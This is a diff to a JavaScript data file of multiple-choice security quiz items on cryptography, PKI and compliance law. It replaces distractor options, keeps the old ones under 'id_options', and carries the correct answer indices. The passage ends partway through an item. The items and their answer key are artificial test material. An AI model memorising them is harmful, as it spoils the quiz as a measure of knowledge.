@@ -569,14 +569,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptographic email security protocol attaches a digital signature to email headers that receiving servers verify using a public key published in the sender's DNS records?"
      ],
      "options": [
+      "STARTTLS",
+      "DKIM (DomainKeys Identified Mail)",
+      "SPF (Sender Policy Framework)",
+      "S/MIME Gateway Certificate"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "DKIM adds a cryptographic digital signature to outbound emails to verify sender authenticity and header integrity.",
+     "id_options": [
       "Certificate Authority (CA)",
       "DKIM (DomainKeys Identified Mail)",
       "Secure Shell (SSH / SSH-2)",
       "X.509"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "DKIM adds a cryptographic digital signature to outbound emails to verify sender authenticity and header integrity."
+     ]
     },
     {
      "number": 39,
@@ -585,14 +591,20 @@ window.DESCRIPTION_SOURCE = {
       "What asymmetric encryption standard relies mathematically on the computational difficulty of solving the Elliptic Curve Discrete Logarithm Problem (ECDLP), offering equivalent 3072-bit RSA security with only a 256-bit key length?"
      ],
      "options": [
+      "Elliptic Curve Cryptography (ECC)",
+      "Diffie-Hellman (DH)",
+      "ElGamal",
+      "Digital Signature Algorithm (DSA)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "ECC provides ultra-strong security with much smaller key sizes compared to RSA due to the hardness of ECDLP.",
+     "id_options": [
       "PKI",
       "Elliptic Curve Cryptography (ECC)",
       "AES",
       "Digital signature"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "ECC provides ultra-strong security with much smaller key sizes compared to RSA due to the hardness of ECDLP."
+     ]
     },
     {
      "number": 40,
@@ -602,13 +614,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "AES-GCM (Galois/Counter Mode)",
-      "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
-      "Elliptic Curve Cryptography (ECC)",
-      "Certificate Authority (CA)"
+      "AES-ECB (Electronic Codebook)",
+      "AES-CBC (Cipher Block Chaining)",
+      "AES-CTR (Counter Mode)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "AES-GCM combines counter mode encryption with a Galois field authentication tag to provide AEAD protection."
+     "note": "AES-GCM combines counter mode encryption with a Galois field authentication tag to provide AEAD protection.",
+     "id_options": [
+      "AES-GCM (Galois/Counter Mode)",
+      "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
+      "Elliptic Curve Cryptography (ECC)",
+      "Certificate Authority (CA)"
+     ]
     },
     {
      "number": 41,
@@ -617,14 +635,20 @@ window.DESCRIPTION_SOURCE = {
       "What dedicated physical hardware device stores master encryption keys and performs high-speed cryptographic operations inside a tamper-evident physical enclosure?"
      ],
      "options": [
+      "Trusted Platform Module (TPM)",
+      "Smart Card Reader",
+      "Hardware Security Module (HSM)",
+      "Self-Encrypting Drive (SED)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "HSMs are specialized physical computing devices that safeguard and manage digital keys for strong authentication and crypto operations.",
+     "id_options": [
       "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
       "Hardware Security Module (HSM)",
       "DKIM (DomainKeys Identified Mail)",
       "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "HSMs are specialized physical computing devices that safeguard and manage digital keys for strong authentication and crypto operations."
+     ]
     },
     {
      "number": 42,
@@ -633,14 +657,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source utility allows users to create transparent, encrypted disk volumes (containers) or encrypt entire hard drives using ciphers like AES, Twofish, and Serpent?"
      ],
      "options": [
+      "FileVault",
+      "VeraCrypt",
+      "BitLocker",
+      "GnuPG"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "VeraCrypt is a free open-source disk encryption software based on TrueCrypt.",
+     "id_options": [
       "Elliptic Curve Cryptography (ECC)",
       "Sender's private key",
       "VeraCrypt",
       "S/MIME (Secure/Multipurpose Internet Mail Extensions)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "VeraCrypt is a free open-source disk encryption software based on TrueCrypt."
+     ]
     },
     {
      "number": 43,
@@ -649,14 +679,20 @@ window.DESCRIPTION_SOURCE = {
       "In a Public Key Infrastructure (PKI), what entity is responsible for verifying identity requests and issuing signed X.509 digital certificates to users or servers?"
      ],
      "options": [
+      "Key Distribution Center (KDC)",
+      "Certificate Authority (CA)",
+      "Registration Database (RD)",
+      "Validation Authority (VA)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "A Certificate Authority (CA) acts as the trusted anchor in PKI, issuing and signing digital certificates.",
+     "id_options": [
       "SHA-256",
       "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography",
       "Decryption",
       "Certificate Authority (CA)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "A Certificate Authority (CA) acts as the trusted anchor in PKI, issuing and signing digital certificates."
+     ]
     },
     {
      "number": 44,
@@ -665,14 +701,20 @@ window.DESCRIPTION_SOURCE = {
       "What key size options are natively supported by the Advanced Encryption Standard (AES)?"
      ],
      "options": [
+      "128, 192, and 256 bits",
+      "56, 112, and 168 bits",
+      "128, 256, and 512 bits",
+      "64, 128, and 256 bits"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "AES (FIPS 197) specifies key lengths of 128, 192, or 256 bits with a fixed 128-bit block size.",
+     "id_options": [
       "Galois/Counter Mode (GCM)",
       "The Birthday Paradox / Birthday Attack",
       "128, 192, and 256 bits",
       "Registration Authority (RA)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "AES (FIPS 197) specifies key lengths of 128, 192, or 256 bits with a fixed 128-bit block size."
+     ]
     },
     {
      "number": 45,
@@ -681,14 +723,20 @@ window.DESCRIPTION_SOURCE = {
       "What digital certificate standard defines the structural format for public key certificates, including fields like Subject, Issuer, Validity Period, and Public Key?"
      ],
      "options": [
-      "VeraCrypt",
-      "Decryption",
-      "Advanced Encryption Standard (AES / Rijndael)",
+      "LDAPv3",
+      "PKCS#7",
+      "X.500",
       "X.509"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "ITU-T X.509 specifies standard formats for public key certificates and certification path validation."
+     "note": "ITU-T X.509 specifies standard formats for public key certificates and certification path validation.",
+     "id_options": [
+      "VeraCrypt",
+      "Decryption",
+      "Advanced Encryption Standard (AES / Rijndael)",
+      "X.509"
+     ]
     },
     {
      "number": 46,
@@ -697,14 +745,20 @@ window.DESCRIPTION_SOURCE = {
       "What emerging field of cryptography focuses on developing algorithms that remain secure against cryptanalytic attacks launched by powerful future Quantum Computers (such as Shor's algorithm)?"
      ],
      "options": [
+      "Lightweight Cryptography",
+      "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography",
+      "Homomorphic Encryption",
+      "Quantum Key Distribution (QKD) over optical fiber"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Post-Quantum Cryptography (PQC) targets mathematical problems (e.g., lattice-based cryptography) that quantum computers running Shor's algorithm cannot solve efficiently.",
+     "id_options": [
       "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography",
       "Hashing",
       "AES",
       "Symmetric encryption"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Post-Quantum Cryptography (PQC) targets mathematical problems (e.g., lattice-based cryptography) that quantum computers running Shor's algorithm cannot solve efficiently."
+     ]
     },
     {
      "number": 47,
@@ -714,13 +768,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "However, it is well-suited to securely negotiate keys for use with symmetric cryptography.",
-      "A method or pathway used by an attacker to gain unauthorized access to a system",
-      "The computational difficulty of factoring the product of two large prime numbers.",
-      "Hash-based Message Authentication Code (HMAC / RFC 2104)"
+      "It is faster than symmetric cryptography for encrypting large amounts of data.",
+      "It lets both parties communicate without exchanging any key at all.",
+      "It removes the need for any digital certificate on the server."
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Asymmetric cryptography is slow but good for agreeing on a secret key safely. SSL/TLS uses it for the key exchange, then uses fast symmetric encryption for the data."
+     "note": "Asymmetric cryptography is slow but good for agreeing on a secret key safely. SSL/TLS uses it for the key exchange, then uses fast symmetric encryption for the data.",
+     "id_options": [
+      "However, it is well-suited to securely negotiate keys for use with symmetric cryptography.",
+      "A method or pathway used by an attacker to gain unauthorized access to a system",
+      "The computational difficulty of factoring the product of two large prime numbers.",
+      "Hash-based Message Authentication Code (HMAC / RFC 2104)"
+     ]
     },
     {
      "number": 48,
@@ -729,14 +789,20 @@ window.DESCRIPTION_SOURCE = {
       "Which service in a PKI will vouch for the identity of an individual or company?"
      ],
      "options": [
+      "CBC",
+      "CA",
+      "CR",
+      "KDC"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "In a Public Key Infrastructure (PKI), the Certificate Authority (CA) is the trusted entity responsible for: Verifying the identity of individuals, companies, or entities. Issuing digital certificates that vouch for the authenticity of public keys and associated identities.",
+     "id_options": [
       "Advanced Encryption Standard (AES / Rijndael)",
       "Secure Shell (SSH / SSH-2)",
       "CA",
       "Decryption"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "In a Public Key Infrastructure (PKI), the Certificate Authority (CA) is the trusted entity responsible for: Verifying the identity of individuals, companies, or entities. Issuing digital certificates that vouch for the authenticity of public keys and associated identities."
+     ]
     },
     {
      "number": 49,
@@ -745,14 +811,20 @@ window.DESCRIPTION_SOURCE = {
       "In this form of encryption algorithm, every individual block contains 64-bit data, and three keys are used, where each key consists of 56 bits. Which is this encryption algorithm?"
      ],
      "options": [
+      "AES",
+      "IDEA",
+      "Triple Data Encryption Standard",
+      "Blowfish"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Triple DES (3DES) runs the DES algorithm three times on each 64-bit block, usually with two or three different keys. It is stronger than DES but slow, and is now deprecated in favor of AES.",
+     "id_options": [
       "Triple Data Encryption Standard",
       "Certificate Authority (CA)",
       "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
       "TPM"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Triple DES (3DES) runs the DES algorithm three times on each 64-bit block, usually with two or three different keys. It is stronger than DES but slow, and is now deprecated in favor of AES."
+     ]
     },
     {
      "number": 50,
@@ -761,14 +833,20 @@ window.DESCRIPTION_SOURCE = {
       "What piece of hardware on a computer's motherboard generates encryption keys and only releases a part of the key so that decrypting a disk on a new piece of hardware is not possible?"
      ],
      "options": [
-      "X.509",
-      "Digital signature",
-      "Secure Shell (SSH / SSH-2)",
+      "UEFI",
+      "GPU",
+      "CPU",
       "TPM"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "The Trusted Platform Module is a security chip on the motherboard that creates and stores cryptographic keys and checks that the system was not tampered with at startup. BitLocker can use it."
+     "note": "The Trusted Platform Module is a security chip on the motherboard that creates and stores cryptographic keys and checks that the system was not tampered with at startup. BitLocker can use it.",
+     "id_options": [
+      "X.509",
+      "Digital signature",
+      "Secure Shell (SSH / SSH-2)",
+      "TPM"
+     ]
     },
     {
      "number": 51,
@@ -777,14 +855,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following is the structure designed to verify and authenticate the identity of individuals within the enterprise taking part in a data exchange?"
      ],
      "options": [
+      "Biometrics",
+      "SOA",
+      "PKI",
+      "Single sign on"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "PKI (Public Key Infrastructure) is a system designed to manage the keys and certificates used to authenticate and verify the identity of individuals or entities within an enterprise, especially during secure data exchanges. PKI uses asymmetric encryption to ensure secure communications and digital signatures for authentication purposes.",
+     "id_options": [
       "Certificate Authority (CA)",
       "Asymmetric encryption",
       "ITU-T X.509 Standard (RFC 5280)",
       "PKI"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "PKI (Public Key Infrastructure) is a system designed to manage the keys and certificates used to authenticate and verify the identity of individuals or entities within an enterprise, especially during secure data exchanges. PKI uses asymmetric encryption to ensure secure communications and digital signatures for authentication purposes."
+     ]
     },
     {
      "number": 52,
@@ -793,14 +877,20 @@ window.DESCRIPTION_SOURCE = {
       "What symmetric encryption standard adopted by NIST in 2001 operates on 128-bit blocks using key lengths of 128, 192, or 256 bits?"
      ],
      "options": [
+      "Triple Data Encryption Standard (3DES)",
+      "Data Encryption Standard (DES)",
+      "Advanced Encryption Standard (AES / Rijndael)",
+      "Blowfish"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "AES, based on the Rijndael algorithm, is the standard symmetric block cipher. It encrypts 128-bit blocks with 128, 192 or 256-bit keys and replaced DES.",
+     "id_options": [
       "ITU-T X.509 Standard (RFC 5280)",
       "CA",
       "TPM",
       "Advanced Encryption Standard (AES / Rijndael)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "AES, based on the Rijndael algorithm, is the standard symmetric block cipher. It encrypts 128-bit blocks with 128, 192 or 256-bit keys and replaced DES."
+     ]
     },
     {
      "number": 53,
@@ -809,14 +899,20 @@ window.DESCRIPTION_SOURCE = {
       "What modern block cipher mode provides Authenticated Encryption with Associated Data (AEAD), combining high-speed encryption with hardware-accelerated integrity verification?"
      ],
      "options": [
+      "Cipher Block Chaining (CBC)",
+      "Output Feedback (OFB)",
+      "Galois/Counter Mode (GCM)",
+      "Electronic Codebook (ECB)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "GCM pairs Counter (CTR) mode encryption with universal hashing over a binary Galois field (GHASH). It provides simultaneous confidentiality and data integrity authentication. Because it can be parallelized in hardware, GCM is the standard mode for modern TLS 1.3 and IPsec.",
+     "id_options": [
       "TPM",
       "Galois/Counter Mode (GCM)",
       "Registration Authority (RA)",
       "Diffie-Hellman Key Exchange (DH / ECDH)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "GCM pairs Counter (CTR) mode encryption with universal hashing over a binary Galois field (GHASH). It provides simultaneous confidentiality and data integrity authentication. Because it can be parallelized in hardware, GCM is the standard mode for modern TLS 1.3 and IPsec."
+     ]
     },
     {
      "number": 54,
@@ -825,14 +921,20 @@ window.DESCRIPTION_SOURCE = {
       "What mathematical hardness assumption underpins the security of the RSA public-key cryptosystem?"
      ],
      "options": [
+      "The difficulty of solving the discrete logarithm problem on an elliptic curve.",
+      "The difficulty of reversing a substitution and permutation network.",
+      "The difficulty of finding two inputs that produce the same hash value.",
+      "The computational difficulty of factoring the product of two large prime numbers."
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "RSA relies on the fact that while multiplying two large prime numbers (n = p × q) is computationally trivial, determining the original prime factors p and q from a 2048-bit or 4096-bit composite integer n is mathematically infeasible with classical computers.",
+     "id_options": [
       "The computational difficulty of factoring the product of two large prime numbers.",
       "However, it is well-suited to securely negotiate keys for use with symmetric cryptography.",
       "A method or pathway used by an attacker to gain unauthorized access to a system",
       "Hash-based Message Authentication Code (HMAC / RFC 2104)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "RSA relies on the fact that while multiplying two large prime numbers (n = p × q) is computationally trivial, determining the original prime factors p and q from a 2048-bit or 4096-bit composite integer n is mathematically infeasible with classical computers."
+     ]
     },
     {
      "number": 55,
@@ -841,14 +943,20 @@ window.DESCRIPTION_SOURCE = {
       "What asymmetric cryptographic approach provides equivalent security to RSA with significantly smaller key sizes (e.g., a 256-bit key equivalent to 3072-bit RSA)?"
      ],
      "options": [
+      "Diffie-Hellman over a Prime Field",
+      "ElGamal Encryption",
+      "Digital Signature Algorithm (DSA)",
+      "Elliptic Curve Cryptography (ECC)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "ECC is based on the algebraic structure of elliptic curves over finite fields (the Elliptic Curve Discrete Logarithm Problem). Because solving the ECDLP is exponentially harder than integer factorization, ECC uses smaller keys, dramatically reducing CPU consumption and network bandwidth on mobile and IoT hardware.",
+     "id_options": [
       "Advanced Encryption Standard (AES / Rijndael)",
       "The Birthday Paradox / Birthday Attack",
       "Elliptic Curve Cryptography (ECC)",
       "VeraCrypt"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "ECC is based on the algebraic structure of elliptic curves over finite fields (the Elliptic Curve Discrete Logarithm Problem). Because solving the ECDLP is exponentially harder than integer factorization, ECC uses smaller keys, dramatically reducing CPU consumption and network bandwidth on mobile and IoT hardware."
+     ]
     },
     {
      "number": 56,
@@ -857,14 +965,20 @@ window.DESCRIPTION_SOURCE = {
       "What key exchange protocol allows two parties to establish a shared symmetric secret over an untrusted, eavesdropped communication channel without transmitting the secret itself?"
      ],
      "options": [
+      "RSA Digital Signature (RSA-PSS)",
+      "Advanced Encryption Standard Key Wrap (AES-KW)",
+      "Hash-based Message Authentication Code (HMAC)",
+      "Diffie-Hellman Key Exchange (DH / ECDH)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Diffie-Hellman relies on the difficulty of the discrete logarithm problem. Both parties exchange public numbers and combine them with their private numbers to independently derive the identical shared symmetric key. Ephemeral Diffie-Hellman (DHE/ECDHE) provides Perfect Forward Secrecy.",
+     "id_options": [
       "Diffie-Hellman Key Exchange (DH / ECDH)",
       "Elliptic Curve Cryptography (ECC)",
       "Decryption",
       "TPM"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Diffie-Hellman relies on the difficulty of the discrete logarithm problem. Both parties exchange public numbers and combine them with their private numbers to independently derive the identical shared symmetric key. Ephemeral Diffie-Hellman (DHE/ECDHE) provides Perfect Forward Secrecy."
+     ]
     },
     {
      "number": 57,
@@ -873,14 +987,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptographic property ensures that compromise of a server's long-term private key in the future cannot decrypt previously recorded network traffic sessions?"
      ],
      "options": [
+      "Key Escrow",
+      "Perfect Forward Secrecy (PFS)",
+      "Collision Resistance",
+      "Non-Repudiation"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "PFS generates temporary, ephemeral session keys (using ECDHE) for every individual TLS connection. The server's static private key is used only to authenticate the handshake, never to encrypt the session data. Even if an adversary steals the server's master private key years later, past captured traffic remains undecryptable.",
+     "id_options": [
       "DKIM (DomainKeys Identified Mail)",
       "Encryption",
       "TPM",
       "Perfect Forward Secrecy (PFS)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "PFS generates temporary, ephemeral session keys (using ECDHE) for every individual TLS connection. The server's static private key is used only to authenticate the handshake, never to encrypt the session data. Even if an adversary steals the server's master private key years later, past captured traffic remains undecryptable."
+     ]
     },
     {
      "number": 58,
@@ -889,14 +1009,20 @@ window.DESCRIPTION_SOURCE = {
       "What mathematical probability paradox demonstrates that finding two arbitrary inputs that hash to the same value requires far fewer attempts than finding an input matching a specific hash?"
      ],
      "options": [
+      "The Monty Hall Problem / Guessing Attack",
+      "The Birthday Paradox / Birthday Attack",
+      "The Meet-in-the-Middle / Known-Plaintext Attack",
+      "The Pigeonhole Preimage / Exhaustive Search"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Based on probability theory, in a room of 23 people, there is a 50% chance two people share a birthday. Mathematically, finding a collision in an n-bit hash function requires only approximately 2^(n/2) attempts, not 2^n. This explains why MD5 (128-bit) can be broken in roughly 2^(64) operations.",
+     "id_options": [
       "Registration Authority (RA)",
       "The Birthday Paradox / Birthday Attack",
       "AES",
       "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Based on probability theory, in a room of 23 people, there is a 50% chance two people share a birthday. Mathematically, finding a collision in an n-bit hash function requires only approximately 2^(n/2) attempts, not 2^n. This explains why MD5 (128-bit) can be broken in roughly 2^(64) operations."
+     ]
     },
     {
      "number": 59,
@@ -905,14 +1031,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptographic construction combines a cryptographic hash function with a secret shared key to verify both data integrity and authentication?"
      ],
      "options": [
+      "Salted Password Hash (bcrypt / scrypt)",
+      "Hash-based Message Authentication Code (HMAC / RFC 2104)",
+      "Cyclic Redundancy Check (CRC32 / Adler)",
+      "Digital Signature (RSA / DSA)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "A standard hash alone does not verify origin authenticity because an attacker could alter the data and recompute the hash. HMAC mixes a secret key with the message across inner and outer hash passes (HMAC = hash((key ^ opad) + hash((key ^ ipad) + message))), guaranteeing that only parties possessing the secret key can generate a valid MAC.",
+     "id_options": [
       "The computational difficulty of factoring the product of two large prime numbers.",
       "Payment Card Industry Data Security Standard (PCI DSS)",
       "However, it is well-suited to securely negotiate keys for use with symmetric cryptography.",
       "Hash-based Message Authentication Code (HMAC / RFC 2104)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "A standard hash alone does not verify origin authenticity because an attacker could alter the data and recompute the hash. HMAC mixes a secret key with the message across inner and outer hash passes (HMAC = hash((key ^ opad) + hash((key ^ ipad) + message))), guaranteeing that only parties possessing the secret key can generate a valid MAC."
+     ]
     },
     {
      "number": 60,
@@ -921,14 +1053,20 @@ window.DESCRIPTION_SOURCE = {
       "What international standard format governs digital public key certificates, defining fields for Version, Serial Number, Issuer, Validity Period, Subject, and Extensions?"
      ],
      "options": [
+      "PGP Message Format (RFC 4880)",
+      "ITU-T X.500 Standard (RFC 4510)",
+      "ITU-T X.509 Standard (RFC 5280)",
+      "PKCS #12 Standard (RFC 7292)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "X.509 certificates bind a public key to an identity (person or domain). The certificate is cryptographically signed by a trusted Certificate Authority (CA). Browsers validate the signature chain back to a trusted Root CA bundled in the operating system's trust store.",
+     "id_options": [
       "Elliptic Curve Cryptography (ECC)",
       "DKIM (DomainKeys Identified Mail)",
       "SHA-256",
       "ITU-T X.509 Standard (RFC 5280)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "X.509 certificates bind a public key to an identity (person or domain). The certificate is cryptographically signed by a trusted Certificate Authority (CA). Browsers validate the signature chain back to a trusted Root CA bundled in the operating system's trust store."
+     ]
     },
     {
      "number": 61,
@@ -938,13 +1076,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Registration Authority (RA)",
-      "Triple Data Encryption Standard",
-      "TPM",
-      "ITU-T X.509 Standard (RFC 5280)"
+      "Validation Authority (VA)",
+      "Certificate Repository (CR)",
+      "Key Escrow Agent (KEA)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "The Registration Authority (RA) acts as the identity verifier. It checks organizational credentials, domain ownership, and government IDs. Once verified, the RA instructs the Certificate Authority (CA) to cryptographically sign and issue the X.509 certificate."
+     "note": "The Registration Authority (RA) acts as the identity verifier. It checks organizational credentials, domain ownership, and government IDs. Once verified, the RA instructs the Certificate Authority (CA) to cryptographically sign and issue the X.509 certificate.",
+     "id_options": [
+      "Registration Authority (RA)",
+      "Triple Data Encryption Standard",
+      "TPM",
+      "ITU-T X.509 Standard (RFC 5280)"
+     ]
     },
     {
      "number": 62,
@@ -953,14 +1097,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptanalytic attack against CBC mode encryption manipulates ciphertext padding error messages returned by a server to decrypt data without knowing the key?"
      ],
      "options": [
+      "Padding Oracle Attack (e.g., POODLE, Lucky Thirteen)",
+      "Meet-in-the-Middle Attack (e.g., on 2DES)",
+      "Downgrade Attack (e.g., FREAK, Logjam)",
+      "Birthday Attack (e.g., Sweet32)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "In CBC mode with PKCS#7 padding, if a server returns different HTTP errors for 'invalid padding' vs 'invalid data', an attacker can modify ciphertext bytes and observe the error messages to decrypt the ciphertext byte-by-byte in polynomial time without ever recovering the symmetric key.",
+     "id_options": [
       "Hashing",
       "Secure Shell (SSH / SSH-2)",
       "Padding Oracle Attack (e.g., POODLE, Lucky Thirteen)",
       "SHA-256"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "In CBC mode with PKCS#7 padding, if a server returns different HTTP errors for 'invalid padding' vs 'invalid data', an attacker can modify ciphertext bytes and observe the error messages to decrypt the ciphertext byte-by-byte in polynomial time without ever recovering the symmetric key."
+     ]
     },
     {
      "number": 63,
@@ -969,14 +1119,20 @@ window.DESCRIPTION_SOURCE = {
       "What secure remote terminal protocol operating on TCP port 22 replaced legacy Telnet and rlogin by providing encrypted sessions and public-key host authentication?"
      ],
      "options": [
+      "Secure Shell (SSH / SSH-2)",
+      "Secure Sockets Layer (SSL / TLS)",
+      "IP Security (IPsec / ESP)",
+      "Remote Desktop Protocol (RDP)"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Telnet transmits all usernames, passwords, and terminal keystrokes in cleartext over port 23. SSH provides end-to-end encryption using symmetric ciphers (AES, ChaCha20), integrity verification via HMAC, and host authentication via asymmetric keypairs (RSA, Ed25519).",
+     "id_options": [
       "Galois/Counter Mode (GCM)",
       "Secure Shell (SSH / SSH-2)",
       "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
       "Hashing"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Telnet transmits all usernames, passwords, and terminal keystrokes in cleartext over port 23. SSH provides end-to-end encryption using symmetric ciphers (AES, ChaCha20), integrity verification via HMAC, and host authentication via asymmetric keypairs (RSA, Ed25519)."
+     ]
     },
     {
      "number": 64,
@@ -985,14 +1141,20 @@ window.DESCRIPTION_SOURCE = {
       "What email encryption standard uses public-key cryptography to provide end-to-end digital signing and encryption for MIME data payloads?"
      ],
      "options": [
+      "PEM (Privacy Enhanced Mail transport)",
+      "DKIM (DomainKeys Identified Mail)",
+      "SPF (Sender Policy Framework)",
+      "S/MIME (Secure/Multipurpose Internet Mail Extensions)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "S/MIME (RFC 8551) embeds digital signatures and encryption directly into email messages using X.509 certificates issued by recognized CAs. In contrast, PGP/GPG uses a decentralized 'Web of Trust' model without central Certificate Authorities.",
+     "id_options": [
       "Post-Quantum Cryptography (PQC) / Quantum-Resistant Cryptography",
       "S/MIME (Secure/Multipurpose Internet Mail Extensions)",
       "Padding Oracle Attack (e.g., POODLE, Lucky Thirteen)",
       "Encryption"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "S/MIME (RFC 8551) embeds digital signatures and encryption directly into email messages using X.509 certificates issued by recognized CAs. In contrast, PGP/GPG uses a decentralized 'Web of Trust' model without central Certificate Authorities."
+     ]
     },
     {
      "number": 65,
@@ -1181,14 +1343,20 @@ window.DESCRIPTION_SOURCE = {
       "Which US federal statute serves as the primary legislation prohibiting unauthorized access to computers, hacking, and data theft?"
      ],
      "options": [
+      "Sarbanes-Oxley Act (SOX)",
+      "Digital Millennium Copyright Act (DMCA)",
+      "Computer Fraud and Abuse Act (CFAA)",
+      "Health Insurance Portability and Accountability Act (HIPAA)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Computer Fraud and Abuse Act (CFAA) is the primary US federal statute governing cybersecurity crimes and unauthorized access.",
+     "id_options": [
       "ISO/IEC 27001",
       "Australia",
       "HIPAA",
       "Computer Fraud and Abuse Act (CFAA)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The Computer Fraud and Abuse Act (CFAA) is the primary US federal statute governing cybersecurity crimes and unauthorized access."
+     ]
     },
     {
      "number": 78,
@@ -1197,14 +1365,20 @@ window.DESCRIPTION_SOURCE = {
       "Which European regulation governs personal data privacy, enforcing strict consent, data protection rights, and heavy financial penalties for non-compliance?"
      ],
      "options": [
+      "DPA (Data Protection Act 2018)",
+      "HIPAA (Health Insurance Portability and Accountability Act)",
+      "GDPR (General Data Protection Regulation)",
+      "FISMA (Federal Information Security Management Act)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "GDPR is the European Union regulation governing data privacy and personal data processing rights.",
+     "id_options": [
       "GDPR (General Data Protection Regulation)",
       "HIPAA",
       "SOX",
       "Data Protection Act 2018"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "GDPR is the European Union regulation governing data privacy and personal data processing rights."
+     ]
     },
     {
      "number": 79,
@@ -1213,14 +1387,20 @@ window.DESCRIPTION_SOURCE = {
       "What legal compliance standard mandates protection of credit card cardholder data during transactions?"
      ],
      "options": [
+      "HIPAA",
+      "PCI-DSS",
+      "SOX",
+      "GLBA"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "PCI-DSS (Payment Card Industry Data Security Standard) governs credit card payment data security.",
+     "id_options": [
       "PCI-DSS",
       "FISMA",
       "Sarbanes-Oxley Act",
       "GDPR (General Data Protection Regulation)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "PCI-DSS (Payment Card Industry Data Security Standard) governs credit card payment data security."
+     ]
     },
     {
      "number": 80,
@@ -1229,14 +1409,20 @@ window.DESCRIPTION_SOURCE = {
       "What information security law or standard aims at protecting stakeholders and the general public from accounting errors and fraudulent activities within organizations?"
      ],
      "options": [
+      "PCI DSS",
+      "SOX",
+      "HIPAA",
+      "FISMA"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The Sarbanes-Oxley Act (SOX) protects stakeholders and the public from accounting errors and fraud: public companies need accurate financial records and internal controls.",
+     "id_options": [
       "Computer Fraud and Abuse Act (CFAA)",
       "PCI DSS",
       "Health Insurance Portability and Accountability Act (HIPAA)",
       "SOX"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The Sarbanes-Oxley Act (SOX) protects stakeholders and the public from accounting errors and fraud: public companies need accurate financial records and internal controls."
+     ]
     },
     {
      "number": 81,
@@ -1245,14 +1431,20 @@ window.DESCRIPTION_SOURCE = {
       "What European Union privacy regulation imposes strict penalties (up to €20 million or 4% of global annual turnover) for failing to protect personal user data and mandates 72-hour breach notification?"
      ],
      "options": [
